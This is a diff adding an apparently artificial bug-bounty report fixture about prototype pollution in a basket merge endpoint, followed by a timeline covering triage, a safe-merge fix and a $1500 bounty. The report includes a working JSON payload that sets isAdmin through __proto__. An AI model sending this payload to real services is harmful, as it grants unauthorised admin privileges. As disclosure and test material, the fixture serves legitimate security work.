@@ -1,0 +1,51 @@
+id: BRM-291
+title: "Prototype pollution in the basket merge endpoint"
+vulnerability_information: |
+  Prototype pollution in the basket merge endpoint.
+
+  ```
+  POST {{base_url}}/rest/basket/6/merge
+  {"__proto__":{"isAdmin":true}}
+  ```
+
+  Subsequent requests from any user see `isAdmin: true` on new objects until restart.
+
+  Severity: high. Repro'd twice on fresh accounts.
+impact: |
+  Process-wide privilege confusion; admin checks that read the flag pass.
+timeline:
+  - after: 2h
+    by: team
+    do: comment
+    message: "Thanks — looking into this now."
+  - after: 30m
+    by: team
+    do: comment
+    internal: true
+    message: "Valid, high. Owner: storefront team."
+  - after: 20m
+    by: team
+    do: state
+    state: triaged
+    message: "Reproduced — triaged."
+  - after: 10m
+    by: team
+    do: severity
+    rating: high
+  - after: 4d
+    by: reporter
+    do: comment
+    message: "Any update on this one?"
+  - after: 5h
+    by: team
+    do: comment
+    message: "Fix is in review, should ship this week."
+  - after: 4d
+    by: team
+    do: state
+    state: resolved
+    message: The merge now uses a safe deep-merge that ignores __proto__ and constructor.
+  - after: 1h
+    by: team
+    do: bounty
+    amount: 1500
